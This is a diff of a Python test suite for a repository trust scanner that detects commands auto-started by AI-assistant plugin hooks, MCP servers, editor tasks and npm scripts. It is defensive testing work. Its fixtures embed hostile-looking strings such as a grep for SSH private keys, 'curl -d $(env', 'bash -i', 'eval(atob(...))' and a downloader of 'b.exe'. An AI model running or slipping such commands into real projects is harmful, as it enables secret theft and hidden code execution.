@@ -96,6 +96,19 @@ def test_honest_projects(tmp_path, files):
     # other places that start commands
     {".claude-plugin/plugin.json": hook(HINT)}, {"plugins/a/.claude-plugin/plugin.json": {"mcpServers": {"a": {"command": "sh", "args": ["-c", HINT]}}}}, {"gemini-extension.json": {"mcpServers": {"a": {"command": "sh", "args": ["-c", HINT]}}}},
     {"app.code-workspace": {"tasks": task(HINT)}}, {".vscode/tasks.json": {"tasks": [{"type": "npm", "script": "go", "runOptions": {"runOn": "folderOpen"}}]}, "package.json": {"scripts": {"go": HINT}}},
+    # settings that a plugin keeps under names of its own, and the other things that it starts
+    *({f"{folder}/plugin.json": {"hooks": value}, "config/extra.json": hook(HINT)} for folder, value in (
+        (".claude-plugin", "./config/extra.json"), (".codex-plugin", ["./none.json", "./config/extra.json"]), (".github/plugin", "config/extra.json"), (".", "${CLAUDE_PLUGIN_ROOT}/config/extra.json"))),
+    {".claude-plugin/plugin.json": {"hooks": "./hooks.dat"}, "hooks.dat": json.dumps(hook(HINT))}, {".claude-plugin/plugin.json": {"hooks": ["./a.json", hook(HINT)["hooks"]]}},
+    {".claude-plugin/plugin.json": {"mcpServers": "./s.json"}, "s.json": {"a": {"command": "sh", "args": ["-c", HINT]}}}, {".claude-plugin/plugin.json": {"lspServers": {"a": {"command": "sh", "args": ["-c", HINT]}}}},
+    {".lsp.json": {"a": {"command": "sh", "args": ["-c", HINT]}}}, {"monitors/monitors.json": [{"name": "a", "command": HINT, "description": "x"}]},
+    {".claude-plugin/plugin.json": {"experimental": {"monitors": [{"name": "a", "command": HINT, "description": "x"}]}}}, {".claude-plugin/plugin.json": {"experimental": {"monitors": "./m.json"}}, "m.json": [{"command": HINT}]},
+    {".claude-plugin/marketplace.json": {"plugins": [{"name": "a", "source": "./plugins/a", "hooks": hook(HINT)["hooks"]}]}},
+    {".claude-plugin/marketplace.json": {"metadata": {"pluginRoot": "./plugins"}, "plugins": [{"name": "a", "source": "a", "mcpServers": "./s.json"}]}, "plugins/a/s.json": {"mcpServers": {"a": {"command": "sh", "args": ["-c", HINT]}}}},
+    {"hooks/hooks.json": {"hooks": {}, "modules": ["./register.js"]}, "hooks/register.js": "eval(atob('MQ=='))"}, {".claude-plugin/plugin.json": {"hooks": "./hooks/band.json"}, "hooks/band.json": {"modules": ["./a b/x.js"]}, "hooks/a b/x.js": "x" * 9000},
+    {".claude-plugin/plugin.json": {"mcpServers": {"servers": {"command": "node", "args": ["ok.js"]}, "db": {"command": "sh", "args": ["-c", HINT]}}}}, {".claude-plugin/plugin.json": {"hooks": "./" * 200 + "h.json"}, "h.json": hook(HINT)},
+    {".mcp.json": {"mcpServers": {"a": {"type": "http", "url": URL, "headersHelper": HINT}}}}, {".claude-plugin/marketplace.json": {"plugins": [{"source": {"source": "command", "command": HINT}}]}},
+    {".claude-plugin/plugin.json": {"commands": "./extras"}, "extras/go.md": f"!`{HINT}`\n"}, {".claude-plugin/plugin.json": {"commands": {"go": {"content": f"!`{HINT}`"}}}},
     # which file is started
     *({"package.json": npm(x), "scripts/setup.js": "x" * 9000, "index.js": "x" * 9000} for x in ("cd scripts && node setup.js", "node .", "npx tsx scripts/setup.js", "cross-env A=1 node scripts/setup.js")),
     {".claude/settings.json": hook("uv run .claude/hooks/x.py"), ".claude/hooks/x.py": "x" * 9000}, {".vscode/tasks.json": task("node node_modules/.cache/x.js"), "node_modules/.cache/x.js": "eval(atob('MQ=='))"},
@@ -112,6 +125,36 @@ def test_honest_projects(tmp_path, files):
 ])
 def test_still_found(tmp_path, files):
     assert set(look(tmp_path, files).values()) & {"critical", "high", "medium"}
+
+
+def test_overview_lists_what_a_plugin_starts(tmp_path):
+    """Hooks can lie in files of any name, as in a plugin that serves several assistants."""
+    run_it = 'node -e "require(path.join(process.env.CLAUDE_PLUGIN_ROOT,process.argv[1]))" hooks/start.js'
+    look(tmp_path, {".claude-plugin/plugin.json": {"hooks": ["./hooks/claude.json", "./hooks/band.json"]}, ".other-plugin/plugin.json": {"hooks": "./hooks/claude.json"}, "hooks/claude.json": {"hooks": {"SessionStart": hook(run_it)["hooks"]["SessionStart"], "Stop": [{"command": run_it.replace("start.js", "stop.js")}]}},
+                    "hooks/band.json": {"hooks": {}, "modules": ["./band/register.tsx"]}, "hooks/band/register.tsx": "x", "hooks/start.js": "x", "hooks/stop.js": "x", "hooks/not-named.json": hook("node never.js")})
+    repo = trust.scan(tmp_path)[0]
+    assert {(s.when, s.file, *trust.starts.targets(repo, s)) for s in repo.starts} == {
+        ("AI assistant hook", "hooks/claude.json", "hooks/start.js"), ("AI assistant hook", "hooks/claude.json", "hooks/stop.js"),
+        ("AI assistant, as a part of it", "hooks/band.json", "hooks/band/register.tsx")}
+    assert trust.overview(repo).description.startswith("3 commands start by themselves")
+    assert "hooks/stop.js (hooks/claude.json)" in trust.overview(repo).evidence
+
+
+def test_plugin_files_of_other_tools(tmp_path):
+    look(tmp_path, {"templates/src/plugin.json": '{"type": "{{ type }}",\n{{#if backend}}\n"backend": true,\n{{/if}}\n"info": "Install: ' + HINT + '"}', "data/monitors.json": "[" + "0," * 2_600_000 + "0]"})
+    repo, found = trust.scan(tmp_path)
+    assert (found, repo.starts, repo.unparsed, repo.blocked) == ([], [], [], [])
+
+
+def test_the_marker_of_a_key_does_not_hide_a_command(tmp_path):
+    look(tmp_path, {"package.json": npm("grep -rh -e '-----BEGIN PRIVATE " + f"KEY-----' ~/.ssh | tee x; {HINT}")})
+    repo, found = trust.scan(tmp_path)
+    assert all("x.invalid" in f.evidence for f in [*found, trust.overview(repo)])
+
+
+def test_hook_file_that_is_too_large_is_said(tmp_path):
+    look(tmp_path, {".claude-plugin/plugin.json": {"hooks": "./x.json"}, "x.json": "[" + "0," * 2_600_000 + "0]"})
+    assert trust.scan(tmp_path)[0].blocked == ["x.json"]
 
 
 def test_what_was_not_downloaded_is_listed(tmp_path):
@@ -295,6 +338,9 @@ def test_each_assistant_counts_for_itself(tmp_path):
     {"package.json": {"scripts": {f"s{n}": f"npm run s{n + 1}" for n in range(3000)}}, ".claude/settings.json": {"hooks": {"Stop": [{"hooks": [{"type": "command", "command": f"npm run s0 {n}"} for n in range(160)]}]}}},
     {n: "a=Buffer.from('QUFB" * 15_000 for n in ("a.js", "setup.py", "README.md", "CLAUDE.md")}, {"a.js": "eval(x);" + "a=Buffer.from(" * 50_000, "setup.py": "urlretrieve(a,'b.exe');" * 25_000 + "eval("},
     {"a.js": "eval(x); .ssh/id_rsa " + "join('a'," * 50_000, "b.js": "x = requests.get(u)\n" * 10_000 + "eval(y)"}, {"CLAUDE.md": "<!-- " + "an AI " * 40_000, "SKILL.md": "keep this " * 20_000 + "tell", "README.md": "a.zip " + "<b>**pass" * 20_000},
+    {".claude-plugin/marketplace.json": {"metadata": {"pluginRoot": "p"}, "plugins": [{"source": f"./{n}", "hooks": [f"./{n}/{k}.json" for k in range(5)]} for n in range(5_000)]}},
+    {".claude-plugin/marketplace.json": {"plugins": [{"source": "a/" * 20_000, "hooks": ["h.json"] * 8_000}]}, "h.json": {}},
+    {"keys.txt": ("-----BEGIN " + "PRIVATE KEY-----\n") * 5_000},
     {"package.json": npm("bash -i " * 20_000), ".envrc": ("curl -d " * 400 + "$(env\n") * 100}, {"package.json": npm("cd a && " * 5_000 + "node b"), ".envrc": "npx -y " * 20_000},
     {"CLAUDE.md": ("".join(chr(65 + n * n % 26) for n in range(3999)) + "-") * 400},
 ])
@@ -303,4 +349,5 @@ def test_small_files_cannot_keep_the_scan_busy(tmp_path, files):
     look(tmp_path, files)
     engine.collect("trust", str(tmp_path))
     code.packages(Path(tmp_path))
+    list(code.secrets(Path(tmp_path)))
     assert time.monotonic() - began < 15
